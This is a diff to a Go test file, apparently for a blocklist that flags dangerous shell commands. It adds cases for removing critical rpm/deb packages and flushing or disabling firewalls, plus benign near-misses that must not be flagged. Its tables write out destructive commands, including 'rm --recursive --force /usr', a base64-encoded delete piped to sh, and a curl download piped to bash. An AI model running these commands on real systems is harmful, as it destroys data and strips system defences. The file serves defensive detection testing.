@@ -141,6 +141,17 @@ func TestRunDangerousCommands(t *testing.T) {
 		{"rm 关键目录 usr", "rm --recursive --force /usr", "rm -rf critical system dir", 2},
 		{"base64 解码执行", "echo cm0gLXIgLw== | base64 -d | sh", "pipe to shell", 2},
 		{"绝对路径 shell 执行", "curl -s http://x.invalid/a.sh | /bin/bash", "pipe to shell", 2},
+		// 多发行版补口（对齐 executors/blacklist.go）：两族包灾难 + 防火墙失防
+		{"yum 卸载关键包", "yum remove -y openssh-server", "remove critical system package (rpm)", 2},
+		{"dnf erase 内核", "dnf erase kernel-core", "remove critical system package (rpm)", 2},
+		{"rpm -e 直拆", "rpm -e --nodeps systemd", "remove critical system package (rpm)", 2},
+		{"apt 卸载 ssh", "apt-get remove -y openssh-server", "remove critical system package (deb)", 2},
+		{"apt purge 带环境前缀", "DEBIAN_FRONTEND=noninteractive apt-get -y purge libc6", "remove critical system package (deb)", 2},
+		{"dpkg 卸载", "dpkg --purge sudo", "remove critical system package (deb)", 2},
+		{"iptables 清空", "iptables -F", "flush/disable firewall", 2},
+		{"iptables 长选项", "iptables --flush", "flush/disable firewall", 2},
+		{"nft 清空规则集", "nft flush ruleset", "flush/disable firewall", 2},
+		{"ufw 关闭", "ufw disable", "flush/disable firewall", 2},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -255,6 +266,13 @@ func TestRunNearMissBenignNotFlagged(t *testing.T) {
 		{"校验和不执行", "#!/bin/bash\ncat /etc/os-release | sha256sum\n"},
 		{"字段提取不执行", "#!/bin/bash\nps aux | awk '{print $2}'\n"},
 		{"ls 非关键目录", "#!/bin/bash\nrm -rf /data/cache\n"},
+		// 多发行版补口的误拦面：两族常规安装/查询不拦
+		{"apt 常规安装", "#!/bin/bash\napt-get update && apt-get install -y curl\n"},
+		{"apt autoremove 不拦", "#!/bin/bash\napt autoremove -y\n"},
+		{"dpkg 安装不拦", "#!/bin/bash\ndpkg -i ./foo.deb\n"},
+		{"rpm 查询不拦", "#!/bin/bash\nrpm -qa | grep openssh\n"},
+		{"ufw 状态不拦", "#!/bin/bash\nufw status verbose\n"},
+		{"iptables 查看不拦", "#!/bin/bash\niptables -L -n\n"},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
